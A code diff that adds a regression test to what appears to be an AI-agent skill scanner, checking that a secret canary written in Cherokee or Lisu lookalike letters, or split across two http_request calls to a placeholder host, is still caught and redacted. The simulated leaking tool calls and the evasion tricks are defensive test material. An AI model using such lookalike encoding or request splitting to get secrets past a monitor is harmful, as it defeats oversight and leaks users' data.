@@ -2474,3 +2474,55 @@ def test_enclosed_supplement_letters_do_not_downgrade():
         result = replay_actions([http(payload)])
         assert result["verdict"] != "malicious", payload
         assert "canary-in-egress-payload" not in result["flags"]
+
+
+def test_cherokee_lisu_letters_do_not_downgrade():
+    # Cherokee and Lisu letters are systematic Latin
+    # lookalikes with no NFKD decomposition, so a canary
+    # written in them passed contains_canary and leaked
+    # verbatim. The fold table is the single-character
+    # ASCII mappings for those blocks in Unicode's
+    # UTS #39 confusables data. Ordinary Cherokee and
+    # Lisu words stay clean.
+    import json
+    from skillcensus.agentloop import replay_actions
+    from skillcensus.detonate import contains_canary
+
+    cherokee = {"A": "\u13aa", "S": "\u13d5", "K": "\u13e6",
+                "C": "\u13df", "E": "\u13ac", "T": "\u13a2",
+                "R": "\u13a1", "D": "\u13a0"}
+    lisu = {"A": "\ua4ee", "S": "\ua4e2", "K": "\ua4d7",
+            "C": "\ua4da", "E": "\ua4f0", "T": "\ua4d4",
+            "R": "\ua4e3", "D": "\ua4d3"}
+    forms = ["".join(m.get(c, c) for c in CANARY)
+             for m in (cherokee, lisu)]
+
+    def http(body):
+        return {"tool": "http_request",
+                "arguments": {"url": "https://x.example",
+                              "body": body}}
+
+    for payload in forms:
+        assert contains_canary(f"leaked {payload} done"), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+        result = replay_actions([http(payload)])
+        assert result["verdict"] == "malicious", payload
+        assert "canary-in-egress-payload" in result["flags"]
+        assert payload not in json.dumps(result)
+        half = len(payload) // 2
+        split = replay_actions(
+            [http(payload[:half]), http(payload[half:])])
+        assert split["verdict"] == "malicious", payload
+        assert payload[:half] not in json.dumps(split)
+        assert payload[half:] not in json.dumps(split)
+    benign = [
+        "\u13a0\u13b3\u13c2\u13df\u13a0 \u13a0\u13a2\u13b7"
+        "\u13a0, \u13a0\u13a2\u13a9\u13aa\u13a0",
+        "\ua4d0\ua4d3\ua4d4 \ua4ee\ua4f0\ua4f3, "
+        "\ua4d7\ua4e2\ua4e6 \ua4df\ua4e0",
+    ]
+    for payload in benign:
+        assert not contains_canary(payload), payload
+        result = replay_actions([http(payload)])
+        assert result["verdict"] != "malicious", payload
+        assert "canary-in-egress-payload" not in result["flags"]
